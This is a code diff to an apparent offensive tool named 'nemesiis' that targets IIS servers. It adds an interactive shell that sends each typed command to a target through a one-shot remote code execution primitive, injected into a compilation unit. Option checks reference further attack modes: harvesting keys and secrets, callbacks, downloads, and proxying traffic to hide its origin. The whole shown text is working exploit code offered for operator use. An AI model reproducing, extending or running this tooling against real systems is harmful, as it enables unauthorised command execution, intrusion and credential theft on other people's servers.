@@ -2883,6 +2883,69 @@ def contrib_parse(text, known=None):
     return found, [n for n in found if n not in have]
 
 
+def run_shell(args):
+    """Interactive command loop over the one-shot primitive.
+
+    This is NOT a persistent session, and the distinction matters. The technique
+    injects into a compilation unit: `Shared Sub New` compiles to `.cctor`, which
+    runs once and never again for that path. There is no long-lived process to hold
+    a socket, and the target cannot call back to us. So a "shell" here can only be a
+    prompt that fires the existing one-shot exec for each line and prints what came
+    back. That is a real convenience -- it removes a full CLI invocation per command
+    -- but it is a REPL, not a session, and each command costs a request.
+
+    Anything genuinely persistent is a different piece of work: a dropped implant, a
+    reverse connection, or a callback channel. None of that is this.
+
+    Read-only guard: `!` runs a LOCAL shell command on the operator's machine, so it
+    is opt-outable with --shell-no-local.
+    """
+    import subprocess as _sp
+    subprocess_mod = _sp
+    print("nemesiis interactive shell -- REPL over the one-shot exec primitive.")
+    pinned = getattr(args, "winsxs", None)
+    if isinstance(pinned, (list, tuple)):
+        shown = "%d pinned" % len(pinned) if len(pinned) != 1 else pinned[0][:52]
+    else:
+        shown = (pinned or "(auto: corpus order)")[:52]
+    print("  target %s   carrier %s   delay %ss" % (args.target, shown, args.delay))
+    print("  each line costs one request (a fresh compilation). Follows --dry-run.")
+    print("  'exit' or Ctrl-D to leave. '!' prefix runs a LOCAL command."
+          + ("" if not args.shell_no_local else "  (local commands disabled)"))
+    count = 0
+    while True:
+        try:
+            line = input("nemesiis> ")
+        except (EOFError, KeyboardInterrupt):
+            print("")
+            break
+        line = line.strip()
+        if not line:
+            continue
+        if line in ("exit", "quit", ":q"):
+            break
+        if line.startswith("!") and not args.shell_no_local:
+            try:
+                print(subprocess_mod.run(line[1:], shell=True, capture_output=True,
+                                         text=True, timeout=120).stdout, end="")
+            except Exception as error:
+                print("local command failed: %s" % error)
+            continue
+        args.exec_split_cmd = line
+        count += 1
+        try:
+            run_exec_split(args)
+        except DryRunBlocked as blocked:
+            # Do not tear the shell down in dry-run: the operator is previewing a
+            # sequence, so each line should show what would go out.
+            print("DRY-RUN: %s -- no socket opened" % blocked)
+        except Exception as error:
+            print("command failed: %s" % error)
+        print("")
+    print("shell: %d command(s) dispatched" % count)
+    return 0
+
+
 def run_contrib_carriers(args):
     """Enumerate the carrier components present on a host you can read, and print a
     ready-to-paste carriers.txt fragment.
@@ -3284,6 +3347,12 @@ def main():
                         help="route requests through an HTTP proxy (CONNECT for https, "
                              "absolute-URI for http) -- for interception or for not "
                              "sourcing traffic from your own egress")
+    parser.add_argument("--shell", action="store_true",
+                        help="interactive REPL over the exec primitive: type a command, "
+                             "get its output. NOT a persistent session -- each line is a "
+                             "fresh request (the payload runs once per compilation)")
+    parser.add_argument("--shell-no-local", action="store_true",
+                        help="with --shell, disable the '!' local-command escape")
     parser.add_argument("--selftest", action="store_true",
                         help="verify this installation offline (data file + request "
                              "digests); contacts nothing, needs no target")
@@ -3550,6 +3619,17 @@ def main():
             parser.error("--coverage is a standalone offline mode: it contacts "
                          "nothing (combine it with nothing but --iis-version)")
         sys.exit(run_coverage(args))
+    if args.shell:
+        if (args.check or args.cmd or args.callback or args.read or args.native
+                or args.download or args.disclose or args.simple or args.patch_check
+                or args.exec_cmd or args.exec_split_cmd or args.contrib_carriers
+                or args.harvest in ("keys", "secrets", "all")):
+            if args.exec_split_cmd:      # allow a first command to be pre-seeded
+                pass
+            else:
+                parser.error("--shell is a standalone interactive mode "
+                             "(only --winsxs/--delay/--exec-sleep/--timeout apply)")
+        sys.exit(run_shell(args))
     if args.selftest:
         if (args.target or args.fleet or args.check or args.cmd or args.callback or args.read
                 or args.native or args.download or args.disclose or args.simple
